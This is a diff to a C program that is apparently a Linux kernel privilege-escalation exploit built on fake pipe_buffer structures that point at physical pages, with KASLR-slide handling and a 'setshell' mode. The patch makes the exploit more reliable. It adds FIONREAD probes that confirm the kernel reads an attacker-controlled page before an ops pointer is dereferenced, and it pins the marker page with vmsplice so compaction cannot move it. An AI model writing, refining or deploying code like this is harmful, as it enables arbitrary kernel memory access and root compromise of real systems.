@@ -53,6 +53,7 @@
 #include <sys/stat.h>
 #include <sys/ipc.h>
 #include <sys/msg.h>
+#include <sys/uio.h>
 
 #define TR "/sys/kernel/tracing"
 #define CPU_TRIG 2
@@ -3236,12 +3237,30 @@ static int user_pipe_read(int fd, unsigned char *page,
         (pfn - (MEMSTART_ADDR >> 12)) * STRUCT_PAGE_SIZE;
     unsigned int off = (unsigned int)(phys & 0xfffULL);
     size_t got = 0;
+    int available = -1;
 
     if (!len || len >= 0x1000 ||
         addr < LINEAR_MAP_BASE || addr >= 0xffffffc000000000ULL)
         return -1;
     if (off + len > 0x1000)
         len = 0x1000 - off;
+    /* FIONREAD reads pipe_buffer.len without dereferencing its ops pointer.
+     * Prove that the kernel observes two successive changes to our user page
+     * before letting pipe_read dereference ops on that page. */
+    user_buf_set(page, spage, off, 0x53a, 0);
+    if (ioctl(fd, FIONREAD, &available) != 0 || available != 0x53a)
+    {
+        logf("[-] user pipe backing probe 1: available=%d errno=%d\n",
+             available, errno);
+        return -1;
+    }
+    user_buf_set(page, spage, off, 0x79b, 0);
+    if (ioctl(fd, FIONREAD, &available) != 0 || available != 0x79b)
+    {
+        logf("[-] user pipe backing probe 2: available=%d errno=%d\n",
+             available, errno);
+        return -1;
+    }
     user_buf_set(page, spage, off, 0x1000, 0);
     while (got < len)
     {
@@ -3460,6 +3479,7 @@ static int user_pipe_write(int fd, unsigned char *page,
     unsigned int off;
     ssize_t n;
     int e;
+    int available = -1;
 
     if (addr >= KERNEL_VA_BASE + g_slide &&
         addr < KERNEL_VA_BASE + g_slide + 0x4000000ULL)
@@ -3478,6 +3498,20 @@ static int user_pipe_write(int fd, unsigned char *page,
     off = (unsigned int)(phys & 0xfffULL);
     if (off + len > 0x1000)
         len = 0x1000 - off;
+    user_buf_set(page, spage, off, 0x53a, 0x10);
+    if (ioctl(fd, FIONREAD, &available) != 0 || available != 0x53a)
+    {
+        logf("[-] user pipe write backing probe 1: available=%d errno=%d\n",
+             available, errno);
+        return -1;
+    }
+    user_buf_set(page, spage, off, 0x79b, 0x10);
+    if (ioctl(fd, FIONREAD, &available) != 0 || available != 0x79b)
+    {
+        logf("[-] user pipe write backing probe 2: available=%d errno=%d\n",
+             available, errno);
+        return -1;
+    }
     user_buf_set(page, spage, off, 0, 0x10); /* CAN_MERGE */
     errno = 0;
     n = write(fd, buf, len);
@@ -3485,6 +3519,38 @@ static int user_pipe_write(int fd, unsigned char *page,
     logf("[+] user_pipe_write addr=%#llx off=%#x n=%zd errno=%d\n",
          addr, off, n, e);
     return (int)n;
+}
+
+static int marker_pin_check(void)
+{
+    unsigned char *page = mmap(NULL, 0x1000, PROT_READ | PROT_WRITE,
+                               MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    struct iovec iov = {.iov_base = page, .iov_len = 1};
+    int pin_pipe[2] = {-1, -1};
+    int available = -1;
+    unsigned char readback = 0;
+    int ok = 0;
+
+    if (page == MAP_FAILED || pipe(pin_pipe) != 0)
+        goto out;
+    page[0] = 'A';
+    if (vmsplice(pin_pipe[1], &iov, 1, 0) != 1 ||
+        ioctl(pin_pipe[0], FIONREAD, &available) != 0 || available != 1)
+        goto out;
+    page[0] = 'B';
+    if (read(pin_pipe[0], &readback, 1) != 1 || readback != 'B')
+        goto out;
+    ok = 1;
+out:
+    logf("[%c] marker pin check: vmsplice/FIONREAD/mutable page %s "
+         "errno=%d\n", ok ? '+' : '-', ok ? "passed" : "failed", errno);
+    if (pin_pipe[0] >= 0)
+        close(pin_pipe[0]);
+    if (pin_pipe[1] >= 0)
+        close(pin_pipe[1]);
+    if (page != MAP_FAILED)
+        munmap(page, 0x1000);
+    return ok ? 0 : 1;
 }
 
 int main(int argc, char **argv)
@@ -3499,6 +3565,8 @@ int main(int argc, char **argv)
 
     setvbuf(stdout, NULL, _IONBF, 0);
     signal(SIGPIPE, SIG_IGN);
+    if (argc > 1 && !strcmp(argv[1], "pincheck"))
+        return marker_pin_check();
     if (argc > 1 && !strcmp(argv[1], "wait"))
         return wait_child_main(argc > 2 ? argv[2] : "verify");
     if (argc > 1 && !strcmp(argv[1], "setshell"))
@@ -3779,6 +3847,7 @@ int main(int argc, char **argv)
     {
         struct plant_res r;
         int pf[2] = {-1, -1};
+        int marker_pin_pipe[2] = {-1, -1};
         char ch;
         long n;
         unsigned long long val = 0;
@@ -3807,11 +3876,39 @@ int main(int argc, char **argv)
             logf("[-] marker mmap failed errno=%d\n", errno);
             return 1;
         }
+        /* vmsplice keeps an extra page reference in a separate, unread pipe.
+         * Unlike mlock, that reference prevents compaction from migrating the
+         * PFN while the fake pipe_buffer still addresses it by physical page.
+         * Create the pipe before the allocation trace so its own allocations
+         * cannot be mistaken for the marker data page. */
+        if (pipe(marker_pin_pipe) != 0)
+        {
+            logf("[-] marker pin pipe failed errno=%d\n", errno);
+            return 1;
+        }
         g_pipe_addr = g_pipe_bufs = 0;
         g_pipe_info_hits = g_pipe_buf_hits = 0;
         trace_start();
         if (mark != MAP_FAILED)
             *mark = 0x1122334455667788ULL;
+        {
+            struct iovec marker_iov = {
+                .iov_base = mark,
+                .iov_len = 1,
+            };
+            ssize_t pinned = vmsplice(marker_pin_pipe[1], &marker_iov, 1, 0);
+
+            if (pinned != 1)
+            {
+                trace_stop();
+                logf("[-] marker vmsplice pin failed n=%zd errno=%d\n",
+                     pinned, errno);
+                close(marker_pin_pipe[0]);
+                close(marker_pin_pipe[1]);
+                return 1;
+            }
+            logf("[+] marker page held by vmsplice pipe\n");
+        }
         if (pipe(pf) != 0)
         {
             trace_stop();
